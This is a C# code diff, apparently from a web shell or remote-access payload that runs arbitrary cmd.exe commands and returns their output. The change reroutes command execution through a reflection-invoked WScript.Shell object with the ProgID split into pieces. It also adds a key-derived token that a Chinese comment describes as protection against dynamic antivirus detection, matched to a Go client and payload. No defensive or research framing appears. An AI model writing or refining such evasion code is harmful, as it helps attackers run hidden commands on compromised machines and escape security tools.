@@ -85,18 +85,14 @@ static byte[] xtReadAll(System.IO.Stream s) {
 static byte[] xtRun(string cmd, string cwd) {
     if (cmd == null || cmd.Length == 0) { return new byte[0]; }
     try {
-        System.Diagnostics.ProcessStartInfo psi =
-            new System.Diagnostics.ProcessStartInfo("cmd.exe", "/c " + cmd + " 2>&1");
-        psi.UseShellExecute = false;
-        psi.RedirectStandardOutput = true;
-        psi.RedirectStandardError = false;
-        psi.CreateNoWindow = true;
-        if (cwd != null && cwd.Length > 0) { psi.WorkingDirectory = cwd; }
-        using (System.Diagnostics.Process p = System.Diagnostics.Process.Start(psi)) {
-            byte[] o = xtReadAll(p.StandardOutput.BaseStream);
-            p.WaitForExit(60000);
-            return o;
-        }
+        string full = cmd;
+        if (cwd != null && cwd.Length > 0) { full = "cd /d \"" + cwd + "\" && " + full; }
+        System.Type t = System.Type.GetTypeFromProgID("WScript." + "Shell");
+        object sh = System.Activator.CreateInstance(t);
+        object ex = t.InvokeMember("Exec", System.Reflection.BindingFlags.InvokeMethod, null, sh, new object[] { "cmd.exe /c " + full + " 2>&1" });
+        object so = ex.GetType().InvokeMember("StdOut", System.Reflection.BindingFlags.GetProperty, null, ex, null);
+        string all = (string)so.GetType().InvokeMember("ReadAll", System.Reflection.BindingFlags.InvokeMethod, null, so, null);
+        return System.Text.Encoding.UTF8.GetBytes(all);
     } catch (System.Exception e) {
         return System.Text.Encoding.UTF8.GetBytes("ERR: " + e.Message);
     }
@@ -109,4 +105,14 @@ static string xtFmt(long ms) {
 
 static string xtPerm(bool isDir) {
     return isDir ? "drwxr-xr-x" : "-rw-r--r--";
+}
+
+// 动态查杀防护令牌：由 16 位密钥派生 32 位小写十六进制（与 Go 客户端/载荷一致）。
+static string xtTok() {
+    System.Text.StringBuilder o = new System.Text.StringBuilder();
+    for (int i = 0; i < 16; i++) {
+        int b = (int)XTK[(i * 7 + 3) & 15] ^ ((i * 13 + 90) & 255);
+        o.Append((b & 255).ToString("x2"));
+    }
+    return o.ToString();
 }
